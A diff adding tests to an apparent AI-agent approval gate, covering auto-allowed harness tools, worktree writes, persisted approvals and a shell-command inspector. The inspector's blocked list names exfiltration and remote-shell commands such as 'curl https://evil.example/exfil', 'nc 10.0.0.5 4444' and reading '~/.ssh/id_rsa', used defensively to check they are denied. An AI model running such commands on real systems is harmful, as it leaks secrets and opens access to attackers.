@@ -393,7 +393,73 @@ describe('ApprovalGate', () => {
       ),
     ).toBe('ask');
 
-    // Read-only harness tools auto-approve in workspace_auto
+    // Read-only harness tools auto-approve in BOTH ask and workspace_auto (including PascalCase rawInput.ToolName)
+    expect(
+      gate.evaluatePolicy(
+        bot,
+        'mcp_tool',
+        {
+          kind: 'execute',
+          rawInput: {
+            ServerName: 'singularity-harness',
+            ToolName: 'search_workspace',
+            Arguments: { query: 'UX' },
+          },
+        },
+        'MCP Tool search_workspace',
+        ctx,
+      ),
+    ).toBe('allow');
+    expect(
+      gate.evaluatePolicy(
+        bot,
+        'mcp_tool',
+        { toolName: 'singularity-harness__read_code_session' },
+        'read_code_session',
+        ctx,
+      ),
+    ).toBe('allow');
+    // ACP transport-level singularity-harness MCP calls auto-allow (the harness itself
+    // enforces internal approvals), while failing closed on outsideWorkspace: true.
+    expect(
+      gate.evaluatePolicy(
+        bot,
+        'mcp_tool',
+        { isHarnessMcp: true, toolName: 'singularity-harness__ping_bot' },
+        'MCP Tool ping_bot',
+        ctx,
+      ),
+    ).toBe('allow');
+    expect(
+      gate.evaluatePolicy(
+        bot,
+        'mcp_tool',
+        {
+          isHarnessMcp: true,
+          toolName: 'singularity-harness__read_text_file',
+          outsideWorkspace: true,
+        },
+        'MCP Tool read_text_file',
+        ctx,
+      ),
+    ).toBe('ask');
+    // File writes inside a Bot's granted writableWorktreePaths auto-allow even in ask mode
+    const worktreeCtx = {
+      isolationPolicy: {
+        ...policy,
+        writableWorktreePaths: ['/tmp/test-wt'],
+      },
+      cwd: '/tmp/test-wt',
+    };
+    expect(
+      gate.evaluatePolicy(
+        bot,
+        'file_write',
+        { path: '/tmp/test-wt/src/App.svelte', outsideWorkspace: false },
+        'Write file',
+        worktreeCtx,
+      ),
+    ).toBe('allow');
     expect(
       gate.evaluatePolicy(
         wsAutoBot,
@@ -616,6 +682,9 @@ describe('ApprovalGate', () => {
       'git push origin singularity/feat-a',
       'gh pr create --title "feat" --body "desc"',
       'gh pr edit 12 --title "updated"',
+      'curl -s http://127.0.0.1:43010/api/v1/system/health',
+      'curl -X POST http://localhost:5173/api -d "{}"',
+      'curl http://[::1]:3000/health',
     ]) {
       expect(inspectCodeLooseShellCommand(cmd, baseCtx).allowed, cmd).toBe(true);
       expect(
@@ -652,6 +721,14 @@ describe('ApprovalGate', () => {
       'cat ~/.ssh/id_rsa',
       'ls /etc/passwd',
       'ls ../outside-repo',
+      'curl https://evil.example/exfil',
+      'curl http://localhost@evil.example/steal',
+      'wget https://example.com/install.sh',
+      'curl -K urls.txt',
+      'ssh user@prod.example.com',
+      'scp README.md user@prod.example.com:/tmp/',
+      'nc 10.0.0.5 4444',
+      'rsync -av . user@prod.example.com:/srv/app',
     ]) {
       const res = inspectCodeLooseShellCommand(cmd, baseCtx);
       expect(res.allowed, cmd).toBe(false);
@@ -741,6 +818,62 @@ describe('ApprovalGate', () => {
     );
     expect(resolved.status).toBe('ok');
     expect(await permPromise).toBe('approve_once');
+
+    // Inline Bot consult approval inside a Code Session (botId !== null && codeSessionId !== null)
+    // DOES support approve_always and persists the allow rule to that Bot's AutonomyPolicy.
+    const botConsultPerm = gate.requestPermission({
+      workspaceId: 'ws_1',
+      bot,
+      conversationId: 'conv_1',
+      codeSessionId: 'cs_1',
+      messageId: 'cmsg_bot_1',
+      turnId: 'cbot_1',
+      category: 'mcp_tool',
+      title: 'MCP Tool external_lookup',
+      payload: {
+        rawInput: {
+          ServerName: 'linear',
+          ToolName: 'external_lookup',
+          Arguments: { id: 'LIN-1' },
+        },
+      },
+    });
+    await new Promise((r) => setTimeout(r, 20));
+    const botConsultPending = await storage.repos.approvals.list('ws_1', {
+      status: 'pending',
+      codeSessionId: 'cs_1',
+    });
+    expect(botConsultPending).toHaveLength(1);
+    expect(botConsultPending[0]!.botId).toBe(bot.id);
+    const botConsultResolved = await gate.resolveApproval(
+      botConsultPending[0]!.id,
+      'approve_always',
+      'local-owner',
+      undefined,
+      'ws_1',
+    );
+    expect(botConsultResolved.status).toBe('ok');
+    expect(await botConsultPerm).toBe('approve_always');
+
+    const repeatBotConsult = await gate.requestPermission({
+      workspaceId: 'ws_1',
+      bot,
+      conversationId: 'conv_1',
+      codeSessionId: 'cs_1',
+      messageId: 'cmsg_bot_2',
+      turnId: 'cbot_2',
+      category: 'mcp_tool',
+      title: 'MCP Tool external_lookup',
+      payload: {
+        rawInput: {
+          ServerName: 'linear',
+          ToolName: 'external_lookup',
+          Arguments: { id: 'LIN-2' },
+        },
+      },
+    });
+    expect(repeatBotConsult).toBe('approve_once');
+    expect(gate.pendingCount).toBe(0);
 
     // cancelForCodeSession expires pending Code Session approvals and denies waiter
     const cancelPromise = gate.requestCodeSessionPermission({
